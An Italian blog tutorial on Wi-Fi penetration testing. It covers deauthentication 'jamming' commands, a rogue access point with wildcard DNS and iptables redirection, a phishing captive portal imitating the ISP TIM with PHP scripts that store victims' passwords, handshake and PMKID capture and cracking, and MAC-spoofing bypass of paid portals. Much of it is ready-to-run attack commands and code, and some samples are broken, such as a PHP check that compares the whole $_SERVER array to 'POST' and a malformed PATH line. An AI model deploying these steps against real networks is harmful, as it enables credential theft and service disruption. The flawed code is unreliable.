@@ -1,0 +1,525 @@
+---
+title: 'Penetration Testing Wifi'
+description: 'Guida approfondita sulle metodologie ed i tool da usare per fare penetration testing nelle reti wifi'
+pubDate: '2026-01-31'
+tags: ["pt"]
+heroImage: '../../assets/wifipt.png'
+---
+import Terminal from '../../components/Terminal.astro';
+
+# Introduzione
+
+L'evoluzione della sicurezza nelle reti wireless IEEE 802.11 ha segnato il passaggio da protocolli rudimentali e intrinsecamente fallati, come il Wired Equivalent Privacy (WEP), a standard moderni basati sul Robust Security Network (RSN), quali il WPA2 e il più recente WPA3. Tuttavia, la natura stessa della comunicazione a radiofrequenza (RF) espone le infrastrutture a una vasta gamma di vettori d'attacco, che spaziano dalla cattura di materiale crittografico per attacchi offline all'emulazione di intere infrastrutture di rete per finalità di ingegneria sociale. Questa analisi tecnica si propone di approfondire le procedure operative per l'esecuzione di penetration testing professionali, integrando i protocolli di gestione delle interfacce, la creazione di punti di accesso malevoli (Rogue AP), la manipolazione dei captive portal e l'estrazione di handshake e PMKID.
+
+
+## Fase preliminare
+
+La fase preliminare di ogni attività di valutazione della sicurezza wireless richiede la transizione di un'interfaccia di rete **da uno stato gestito a uno stato di monitoraggio**. Nei sistemi operativi basati su Linux, questa operazione è complicata dalla presenza di demoni di gestione automatica che tentano costantemente di ripristinare la connettività o di gestire le associazioni con i punti di accesso (AP) noti.
+I **processi principali** che interferiscono con le operazioni di iniezione di frame e cattura raw sono **NetworkManager** e **wpa_supplicant**. Il primo funge da gestore di alto livello per le connessioni di rete, mentre il secondo implementa la suite di protocolli WPA/WPA2/WPA3 e gestisce l'autenticazione a livello di interfaccia. Se questi servizi rimangono attivi, possono causare il cambio improvviso del canale operativo o forzare l'interfaccia a tornare in modalità "Managed", interrompendo la continuità dello sniffing.
+L'utilizzo di **airmon-ng check kill** rappresenta lo **standard** metodologico per identificare ed eliminare questi processi interferenti, inclusi demoni minori come **dhclient** o **avahi-daemon**, che potrebbero tentare di richiedere indirizzi IP o annunciare servizi sulla rete durante le fasi di scansione.
+
+*Per stoppare le interfaccie e i servizi che usano la rete wifi si deve usare:*
+
+
+<Terminal>
+sudo systemctl stop NetworkManager
+</Terminal>
+
+<Terminal>
+sudo systemctl stop wpa_supplicant.service
+</Terminal>
+
+<Terminal>
+sudo airmon-ng check kill
+</Terminal>
+
+## Verifica dello stato della rete
+
+Dopo aver isolato l'hardware dai processi di sistema, è necessario **verificare lo stato delle interfacce**. Sebbene il comando **ifconfig** sia considerato deprecato in molte distribuzioni moderne in favore della suite **iproute2** (ip addr), esso rimane utile per una rapida consultazione dei flag di stato dell'interfaccia. Tuttavia, per le specificità del layer wireless, **iwconfig** è indispensabile per **visualizzare estensioni critiche** quali il livello di potenza di trasmissione (Tx-Power), la sensibilità del ricevitore e, soprattutto, la modalità operativa corrente.
+
+*Per vedere tutte  le interfaccie e controllare il loro risultato si usa:*
+
+<Terminal>
+iwconfig
+</Terminal>
+
+<Terminal>
+ifconfig
+</Terminal>
+
+<Terminal>
+ip addr
+</Terminal>
+
+## Monitor mode
+
+La **modalità monitor** (o RFMON) differisce sostanzialmente dalla **modalità promiscua** utilizzata nelle **reti cablate**. Mentre quest'ultima consente di **catturare tutto il traffico su un segmento di rete** a cui si è già associati, la modalità monitor permette all'interfaccia di **intercettare ogni frame 802.11** che transita su una specifica frequenza, **indipendentemente dal Basic Service Set Identifier** (BSSID) di destinazione e senza la necessità di stabilire un'associazione con un A.
+L'abilitazione della modalità monitor tramite airmon-ng start crea solitamente una **sotto-interfaccia virtuale** (ad esempio wlan0mon) ottimizzata per l'**iniezione di pacchetti**. La specifica del canale (es. canale 6) è fondamentale: le schede wireless **non possono monitorare l'intero spettro** simultaneamente, ma devono essere sintonizzate sulla **frequenza esatta utilizzata dal target** per catturare gli scambi critici di chiavi.
+L'attacco di **deautenticazione**, eseguito tramite aireplay-ng, sfrutta una vulnerabilità intrinseca nel design dei frame di gestione del protocollo 802.11 nelle **versioni precedenti al WPA3**. Poiché questi frame non erano **crittografati** né **autenticati**, un attaccante può inviare un frame di deautenticazione **spoofando l'indirizzo MAC** dell'access point, **forzando la disconnessione** dei client legittimi. Questo costringe il client a **tentare immediatamente una riconnessione**, fase in cui l'attaccante può catturare l'handshake a quattro vie.
+Con l'avvento dello standard WPA3 e l'introduzione dei Protected Management Frames (PMF) tramite lo standard 802.11w, l'efficacia di questi attacchi è stata drasticamente ridotta. Nel WPA3, l'integrità dei frame di gestione è protetta crittograficamente, rendendo i client immuni a tentativi di deautenticazione provenienti da sorgenti non verificate.
+
+*Per mettere la wlan in monitor mode o metterla in monitor mode in un canale specifico si puo usare:*
+
+<Terminal>
+sudo airmon-ng start wlan0
+</Terminal>
+
+*Monitor mode in un canale specifico*
+<Terminal>
+sudo airmon-ng start wlan0 6
+</Terminal>
+
+*Jammer di una rete*
+
+<Terminal>
+sudo aireplay-ng -0 10 -a B8:D5:26:2E:29:59 wlan0 -> solo 10 pacchetti
+</Terminal>
+
+<Terminal>
+sudo aireplay-ng -0 0 -a B8:D5:26:2E:29:59 wlan0 -> pacchetti infiniti
+</Terminal>
+----------------------------------------------------------------------------------------------------------------------------------------------------------------------
+# Fake AP
+
+## Creazione del Fake AP
+
+La creazione di un "Fake AP" o **Rogue Access Point** rappresenta una tecnica di attacco infrastrutturale volta a **deviare il traffico dei client** verso un gateway controllato dall'operatore. Questa configurazione richiede la coordinazione di **tre componenti** software: un **autenticatore** 802.11 (hostapd), un **server** di servizi di rete (dnsmasq) e un motore di **instradamento** basato su iptables.
+
+### hostapd
+
+hostapd è un demone in spazio utente che consente di **trasformare una scheda wireless** dotata di supporto per la modalità Master/AP in un **punto di accesso completo**. Il file di configurazione deve **riflettere fedelmente le capacità dell'hardware** e il livello di sicurezza desiderato per l'attacco.
+Un aspetto critico è la configurazione di un AP "Open", privo di crittografia WPA. In questo scenario, l'assenza dei parametri wpa, **wpa_key_mgmt** e **rsn_pairwise** permette a qualsiasi dispositivo di associarsi senza fornire credenziali, facilitando l'intercettazione iniziale del traffico.
+
+|   Parametro  	|              Descrizione Tecnica             	|
+|:------------:	|:--------------------------------------------:	|
+|   interface  	|   Nome dell'interfaccia fisica o virtuale.   	|
+|    driver    	| Driver di interfaccia (tipicamente nl80211). 	|
+|    hw_mode   	|          Standard IEEE (a, b, g, n).         	|
+|   auth_algs  	|    Algoritmi di autenticazione supportati.   	|
+|      wpa     	|         Versione del protocollo WPA.         	|
+| wpa_key_mgmt 	|     Gestione delle chiavi (es. WPA-PSK).     	|
+| rsn_pairwise 	|      Cipher suite per i dati (es. CCMP).     	|
+
+*Preparazione preliminare*
+
+<Terminal>
+sudo ip link set wlan1 down # wlan ap down
+</Terminal>
+
+<Terminal>
+sudo ip addr add 10.0.0.1/24 dev wlan1 # wlan ap nella sotto rete 10.0.0.1/24
+</Terminal>
+
+<Terminal>
+sudo ip link set wlan1 up # wlan ap up
+</Terminal>
+
+<Terminal>
+ip addr show wlan1 # Per certificare la modifica avvenuta
+</Terminal>
+
+*File di configurazione di hostapd per creare l'AP effettivo*
+
+<Terminal>
+sudo nano /etc/hostapd/fake.conf # Il file di configurazione
+</Terminal>
+
+*Un esempio di file:*
+
+``` bash
+interface=wlan1
+driver=nl80211
+ssid=Pippo-WiFi
+channel=6
+hw_mode=g
+auth_algs=1
+wpa=2
+wpa_key_mgmt=WPA-PSK
+rsn_pairwise=CCMP
+wpa_passphrase=qualsiasipassword
+```
+
+*File di esempio senza protezione wpa:*
+
+``` bash
+interface=wlan1
+driver=nl80211
+ssid=Pippo-WiFi
+channel=6
+hw_mode=g
+auth_algs=1
+```
+
+<Terminal>
+sudo hostapd /etc/hostapd/tim.conf # Avvio dell'AP
+</Terminal>
+
+### dnsmasq
+
+Una volta stabilito il layer fisico tramite **hostapd**, è necessario fornire ai client una **configurazione di rete valida**. **dnsmasq** viene impiegato per la sua leggerezza e per la capacità di **gestire simultaneamente le richieste DHCP e DNS**.
+La tecnica del "**DNS Poisoning**" o "**Wildcard DNS**" è implementata tramite la **direttiva address=/#/10.0.0.1**. Questo comando istruisce il server a **rispondere a qualsiasi interrogazione DNS**, indipendentemente dal dominio richiesto, con l'indirizzo IP del Rogue AP (10.0.0.1).15 Questa manipolazione è il pilastro fondamentale per il funzionamento dei captive portal, poiché garantisce che ogni tentativo di navigazione dell'utente venga **reindirizzato verso il server web** dell'attaccante.
+
+<Terminal>
+sudo nano /etc/dnsmasq.conf # Il file di configurazione
+</Terminal>
+
+*Un esempio di file:*
+
+``` bash
+....
+interface=wlan1
+dhcp-range=10.0.0.10,10.0.0.250,12h
+address=/#/10.0.0.1
+dhcp-option=3,10.0.0.1
+dhcp-option=6,10.0.0.1
+```
+
+<Terminal>
+sudo dnsmasq -C /etc/dnsmasq.conf -d # Avvio di dnsmasq
+</Terminal>
+
+### Creazione del captive portal
+
+Un captive portal è una pagina web che viene **presentata all'utente prima che l'accesso** alla rete esterna venga concesso. Nel contesto di un penetration test, questa interfaccia viene utilizzata per **raccogliere credenziali** attraverso tecniche di **phishing**.
+I moderni sistemi operativi eseguono automaticamente dei test di connettività non appena si collegano a una rete Wi-Fi. Se questi test **non ricevono la risposta attesa**, il sistema assume la presenza di un "**Walled Garden**" (giardino recintato) e attiva **un browser limitato** per permettere l'autenticazione.
+
+| Sistema Operativo 	|                 URL di Test                	|  Risposta Attesa per "Successo"  	|
+|:-----------------:	|:------------------------------------------:	|:--------------------------------:	|
+|      Android      	| connectivitycheck.gstatic.com/generate_204 	|   HTTP Status 204 (No Content)   	|
+|    iOS / macOS    	|    captive.apple.com/hotspot-detect.html   	| Stringa "Success" nel corpo HTML 	|
+|      Windows      	|     msftconnecttest.com/connecttest.txt    	|     "Microsoft Connect Test"     	|
+
+
+L'attaccante **intercetta queste richieste** tramite le regole di iptables e il server DNS malevolo. Invece di permettere il raggiungimento dei server Microsoft o Google, la rete **risponde con un reindirizzamento** HTTP 302 verso la pagina locale.20 Poiché la risposta ottenuta dal **client differisce da quella attesa** (Status 204 o stringa specifica), l'OS **lancia** automaticamente la finestra del **captive portal**.
+
+L'interfaccia di phishing deve essere visivamente convincente, spesso clonando i portali legittimi di provider noti (come TIM, Vodafone o reti aziendali specifiche). La gestione del backend tramite PHP permette di memorizzare le credenziali inserite dall'utente in un file di testo semplice per l'analisi successiva.
+
+
+
+<Terminal>
+mkdir /tmp/phishing
+</Terminal>
+
+<Terminal>
+nano /tmp/phishing/index.html 
+</Terminal>
+
+*Un esempio di file HTML*
+
+```html
+<!DOCTYPE html>
+<html lang="it">
+<head>
+    <meta charset="UTF-8">
+    <title>Accesso WiFi TIM</title>
+</head>
+<body>
+    <h2>Accesso WiFi TIM</h2>
+    <p>Per continuare a navigare inserisci la password del WiFi.</p>
+    <form method="POST" action="cattura.php">
+        <input type="password" name="password" placeholder="Password WiFi">
+        <input type="submit" value="Accedi">
+    </form>
+</body>
+</html>
+```
+
+<Terminal>
+nano /tmp/phishing/cattura.php 
+</Terminal>
+
+*Alcuni esempi di file PHP:*
+
+```php
+<?php
+$password = $_POST['password'] ?? '';
+error_log("Password catturata: " . $password);
+
+echo "<h2>Connessione...</h2>";
+sleep(2);
+header("Location: http://1.1.1.1");
+exit;
+?>
+```
+
+*Un esempio più complesso:*
+
+```php
+<?php
+
+header('Content-Type: text/plain; charset=utf-8');
+
+if ($_SERVER["REQUEST_METHOD"] == "POST") {
+    $username = $_POST['username'] ?? 'N/A';
+    $password = $_POST['password'] ?? 'N/A';
+    $data_to_save = "[" . date("Y-m-d H:i:s") . "] "
+                  . "IP: " . ($_SERVER['REMOTE_ADDR'] ?? 'Unknown IP') . " | "
+                  . "User: " . $username . " | "
+                  . "Pass: " . $password . "\n";
+    $file_path = 'result.txt';
+    $result = file_put_contents($file_path, $data_to_save, FILE_APPEND | LOCK_EX);
+    if ($result !== false) {
+        error_log("Credenziali salvate con successo: $username");
+        header("Location: /page.html");
+        exit();
+    } else {
+        error_log("ERRORE: Impossibile scrivere sul file $file_path.");
+        echo "Si è verificato un errore durante il salvataggio dei dati.";
+    }
+} else {
+    echo "Accesso non consentito.";
+}
+
+?>
+```
+*Un altro esempio:*
+```php
+<?php
+header('Content-Type: text/html; charset=utf-8');
+
+if ($_SERVER == "POST") {
+    $password = $_POST['password']?? 'N/A';
+    $ip = $_SERVER?? 'Unknown';
+    $timestamp = date("Y-m-d H:i:s");
+
+    $log_entry = "[$timestamp] IP: $ip | Password: $password\n";
+    file_put_contents('result.txt', $log_entry, FILE_APPEND | LOCK_EX);
+
+    echo "<h2>Connessione al Wi-Fi in corso...</h2>";
+    echo "<p>Attendere la validazione delle credenziali.</p>";
+    sleep(3);
+    
+    header("Location: http://1.1.1.1");
+    exit();
+}
+?>
+
+```
+<Terminal>
+cd /tmp/phishing
+</Terminal>
+
+<Terminal>
+sudo php -S 0.0.0.0:80 # Server con pagina di captive portal
+</Terminal>
+
+### Impostazioni firewall
+
+Perché il Rogue AP sia efficace, deve agire come un **vero router**, **instradando** il traffico tra i **client** (su wlan1) e la **rete internet** (tipicamente su eth0 o wlan0). Questo richiede l'**abilitazione del forwarding IP nel kernel Linux** e la configurazione del **Network Address Translation** (NAT).
+
+L'uso del target **MASQUERADE** nella catena **POSTROUTING** è essenziale: esso istruisce il sistema a **sovrascrivere l'indirizzo IP sorgente** dei pacchetti provenienti dai client con l'indirizzo IP dell'**interfaccia dell'attaccante** rivolta verso internet, permettendo così la **ricezione delle risposte dal web**.
+Le regole di **PREROUTING** sono invece **responsabili della deviazione del traffico** web (porte 80 e 443) verso il server web locale (porta 80). Sebbene il reindirizzamento della porta 443 (HTTPS) provochi avvisi di sicurezza nel browser dell'utente a causa della discrepanza del certificato SSL, essa è spesso **necessaria per intercettare i tentativi di connessione** che non passano per i probe HTTP standard.
+
+<Terminal>
+sudo sysctl -w net.ipv4.ip_forward=1 # Permette al PC di inoltrare traffico tra interfacce
+</Terminal>
+
+<Terminal>
+sudo iptables -t nat -A POSTROUTING -o eth0 -j MASQUERADE # Per dare internet al dispositivo supponendo che eth0 sia l’interfaccia collegata a Internet e wlan1 quella dell’AP
+</Terminal>
+
+<Terminal>
+sudo iptables -t nat -A PREROUTING -i wlan1 -p tcp --dport 80 -j DNAT --to-destination 10.0.0.1:80 # Forewarding http
+</Terminal>
+
+<Terminal>
+sudo iptables -t nat -A PREROUTING -i wlan1 -p tcp --dport 443 -j REDIRECT --to-port 80 # Forewarding https
+</Terminal>
+*Input (client → AP)*
+
+<Terminal>
+sudo iptables -A INPUT -i wlan1 -p udp --dport 53 -j ACCEPT
+</Terminal>
+
+<Terminal>
+sudo iptables -A INPUT -i wlan1 -p tcp --dport 53 -j ACCEPT
+</Terminal>
+*Forward (client → Internet DNS)*
+
+<Terminal>
+sudo iptables -A FORWARD -i wlan1 -p udp --dport 53 -j ACCEPT
+</Terminal>
+
+<Terminal>
+sudo iptables -A FORWARD -i wlan1 -p tcp --dport 53 -j ACCEPT
+</Terminal>
+
+<Terminal>
+sudo iptables -A FORWARD -i wlan1 -j DROP # forza il redirect verso il portal prima che il client possa navigare
+</Terminal>
+*Il server del portal deve poter rispondere*
+
+<Terminal>
+sudo iptables -A INPUT -i wlan1 -p tcp --dport 80 -j ACCEPT
+</Terminal>
+
+<Terminal>
+sudo iptables -A INPUT -i wlan1 -p tcp --dport 443 -j ACCEPT
+</Terminal>
+### Verificare che i pacchetti arrivano
+
+<Terminal>
+sudo tcpdump -i wlan0 udp port 67 or udp port 68
+</Terminal>
+
+---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+# Cracking Handshake e PMKID
+
+## Introduzione
+
+Quando l'ingegneria sociale non è l'obiettivo primario, la valutazione si concentra sulla **robustezza delle chiavi crittografiche**. Nello standard WPA2-PSK, la sicurezza dell'intera rete dipende dalla **segretezza della Pre-Shared Key** (PSK).
+L'handshake 802.11i è il processo mediante il quale un **client** e un **AP** derivano le **chiavi temporanee per la crittografia** dei dati senza trasmettere mai la password in chiaro. Durante questo scambio, vengono generati un **Anonce** (dal punto di accesso) e un **Snonce** (dal client), che uniti agli indirizzi **MAC** e alla **PSK** producono la **Pairwise Transient Key** (PTK).
+Un attaccante che cattura i **quattro messaggi dell'handshake** (M1, M2, M3, M4) possiede **materiale sufficiente per tentare un attacco a dizionario offline**. Il successo dipende interamente dalla **capacità computazionale** e dalla **qualità della wordlist**, poiché l'attaccante deve calcolare localmente la PTK per ogni parola del dizionario e verificare se il **Message Integrity Check** (MIC) corrisponde a quello catturato.
+
+#### PMKID
+
+Scoperto nel 2018, l'attacco al **Pairwise Master Key Identifier** (PMKID) ha rivoluzionato il penetration testing wireless eliminando la necessità di **attendere l'associazione di un client legittimo**. Il PMKID è un **valore hash incluso** opzionalmente nel **frame RSN Information Element** (RSNIE) per supportare il **roaming veloce** (Fast BSS Transition - 802.11r).
+
+La formula del PMKID è:
+```
+$$PMKID = HMAC-SHA1(PMK, "PMK Name" + MAC_{AP} + MAC_{Client})$$
+```
+Poiché il PMKID viene inviato nel **primo frame (M1) della negoziazione** non appena l'attaccante invia una richiesta di associazione, è possibile estrarre questo valore direttamente dall'AP senza che alcun utente sia connesso. Strumenti come **hcxdumptool** permettono di automatizzare questa cattura, producendo un file hash **compatibile con hashcat** per il cracking accelerato da GPU.
+
+## Cuttura dell'hash
+
+*Individuazione delle reti wifi:*
+
+<Terminal>
+sudo airodump-ng wlan1 # dopo che wlan1 è in monitor mode
+</Terminal>
+
+*Sniffing:*
+
+<Terminal>
+sudo airodump-ng -c Canale_della_rete --bssid bssid_della_rete -w nome_della_rete -cap nome_file_di_salvataggio
+</Terminal>
+
+<Terminal>
+sudo hcxdumptool -i wlan0mon -o pmkid.pcapng --enable_status=15
+</Terminal>
+
+*Verifica che un handshake sia stato catturato:*
+
+<Terminal>
+aircrack-ng handshake.cap
+</Terminal>
+
+<Terminal>
+hcxpcapngtool -i handshake.cap --info
+</Terminal>
+
+*Estrazione PMKID:*
+
+
+<Terminal>
+hcxpcapngtool -o pmkid.hash nome_file_di_salvataggio.cap
+</Terminal>
+
+*Cracking offline:*
+
+<Terminal>
+hashcat -m 16800 pmkid.hash wordlist.txt
+</Terminal>
+
+*In alternativa è possibile usare sempre aircrack*
+
+<Terminal>
+sudo aircrack-ng pcap_file -w wordlist
+</Terminal>
+--------
+## Generazione wordlist
+
+Il punto debole di ogni attacco offline è la **dipendenza da dizionari pre-generati**. Il framework **cook** si distingue dai generatori statici come **crunch** per il suo approccio basato su "**ingredienti**" e "**ricette**", permettendo di creare **wordlist altamente mirate basate sul contesto** dell'obiettivo (nome azienda, data di fondazione, termini tecnici locali).
+
+### Installazione e utilizzo di Cook
+
+#### Installazione
+<Terminal>
+go install -v github.com/glitchedgitz/cook/v2/cmd/cook@latest
+</Terminal>
+
+<Terminal>
+echo 'export PATH=$PATH:PATH:$HOME/go/bin' >> ~/.zshrc # o .bashrc
+</Terminal>
+
+<Terminal>
+source ~/.zshrc # o .bashrc
+</Terminal>
+#### Uso
+<Terminal>
+cook add list_name=parola,parola,parola in lists# Per aggiungere parole alla lista che verrà usata per generare la wordlist
+</Terminal>
+
+<Terminal>
+cook list_name # Per visualizzare se tutte le parole sono state inserite
+</Terminal>
+Può essere creata una lista di parole, una lista di separatori e una lista di caratteri speciali senza problemi
+<Terminal>
+cook add special_char=\!\,\$... in lists # si puo usare \ se i caratteri speciali fanno escape bash e quindi il comando non va a buon fine
+</Terminal>
+
+<Terminal>
+cook list_name list_name list_name special_char -sep separator -m leet[0],title,reverse,samrt -m unique > wordlist.txt
+</Terminal>
+
+ * list_name è stata scritta 3 volte per avere 3 combinazioni della lista di parole
+
+ * special_char è stato inserito come lista e quindi verra messo in combinazione con le 3 liste di parole
+
+ * La lista separator è stata inserita come separatore per dire al programma che quei caratti devono essere usati come separatori e non in combinazione
+
+ * Delle opzioni date in input leet[0] permette di creare parole in codice leet per come password e unique permette di non avere doppioni di password, quindi ogni password nella wordlist sarà univoca
+
+----
+## MAC Spoofing Captive Portal Bypass
+
+Molti captive portal, per migliorare l'esperienza utente ed evitare di richiedere le credenziali a ogni riconnessione, implementano una politica di whitelist basata sull'indirizzo MAC. Una volta che un dispositivo è stato autenticato con successo, il gateway memorizza il suo MAC address e permette il transito illimitato dei pacchetti per la durata della sessione.
+
+Un attaccante può identificare i client già autenticati osservando il traffico sulla rete Wi-Fi tramite airodump-ng. I dispositivi che inviano e ricevono grandi quantità di dati sono con ogni probabilità già autorizzati a navigare.
+Utilizzando macchanger, l'attaccante può clonare l'indirizzo MAC di uno di questi client sulla propria interfaccia. Se il sistema di controllo del portale non implementa controlli aggiuntivi (come l'associazione tra MAC e IP statico o la verifica di token di sessione attivi nel browser), il gateway considererà l'attaccante come il dispositivo già autorizzato, concedendo l'accesso immediato alla rete internet senza passare per la fase di login.
+È importante notare che questa tecnica può causare instabilità nella connessione del client legittimo a causa del conflitto di indirizzi MAC sullo stesso segmento di rete, un segnale che potrebbe allertare sistemi di Intrusion Detection (WIDS) avanzati.
+<Terminal>
+ip addr # Per vedere tutte le interfacce
+</Terminal>
+
+<Terminal>
+sudo systemctl stop NetworkManager #Per stoppare il NetwrkManager
+</Terminal>
+
+<Terminal>
+sudo airmon-ng check kill #Chiudere ogni servizio di rete
+</Terminal>
+
+<Terminal>
+sudo ip link set wlan0 down # Per spegnere la scheda di rete
+</Terminal>
+
+<Terminal>
+sudo macchanger -m new_mac wlan0 # Per cambaire il mac alla wlan0
+</Terminal>
+
+<Terminal>
+sudo ip link set wlan0 up # Per riaccendere la cheda di rete
+</Terminal>
+
+<Terminal>
+sudo systemctl start NetworkManager # Per riattivare il NetworkManager
+</Terminal>
+
+<Terminal>
+ping 8.8.8.8 # Per vedere se si riesce a navigare (il fatto che il protocollo icmp sia permesso non certifica che l'http sia permesso quindi in caso affermativo visitare comunque una pagina web o fare un curl). Se risposta positiva allora captive portal bypass
+</Terminal>
+-----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+# Da WPA2 a WPA3 e Nuovi Vettori d'Attacco
+
+L'introduzione dello standard **WPA3** mira a risolvere strutturalmente le **vulnerabilità scoperte** negli ultimi vent'anni, in particolare rendendo obsoleti gli **attacchi basati sulla cattura passiva degli handshake**.
+
+### SAE e la Protezione contro il Cracking Offline
+
+Il protocollo **Simultaneous Authentication of Equals** (SAE) sostituisce il **PSK** tradizionale con un handshake basato sullo **scambio di chiavi Dragonfly** (un metodo di scambio di chiavi Diffie-Hellman basato su password). SAE garantisce la **Forward Secrecy**, anche se la password della rete venisse scoperta in futuro, il traffico catturato in passato **rimarrebbe criptato** poiché le chiavi di sessione sono generate in modo **unico per ogni associazione**.
+Inoltre, SAE implementa una **resistenza nativa agli attacchi a dizionario offline**. Ogni tentativo di indovinare la password richiede un'**interazione attiva con l'AP**; l'attaccante non può più catturare un singolo pacchetto e testare miliardi di combinazioni localmente, poiché ogni scambio fallito **non fornisce informazioni utili** per il successivo.
+Le Vulnerabilità del Transition Mode (Dragonblood)
+Nonostante i miglioramenti, il periodo di transizione verso il WPA3 ha introdotto **nuove criticità**. Per garantire la compatibilità con i dispositivi più vecchi, molti AP supportano il "**WPA3 Transition Mode**", che permette connessioni WPA2 e WPA3 sullo stesso SSID.
+Questa modalità è vulnerabile agli attacchi di **downgrade** (come quelli della famiglia "Dragonblood"). Un attaccante può **creare un Rogue AP** che dichiara di supportare solo WPA2-PSK. Un client capace di WPA3, ma configurato per connettersi a reti WPA2/WPA3 miste, potrebbe essere **forzato a ripiegare (downgrade) sullo standard WPA2** più debole. Una volta che il client si associa via WPA2, l'attaccante può nuovamente **catturare l'handshake tradizionale** e procedere con il cracking offline della chiave, **invalidando** di fatto **le protezioni introdotte dal WPA3**.
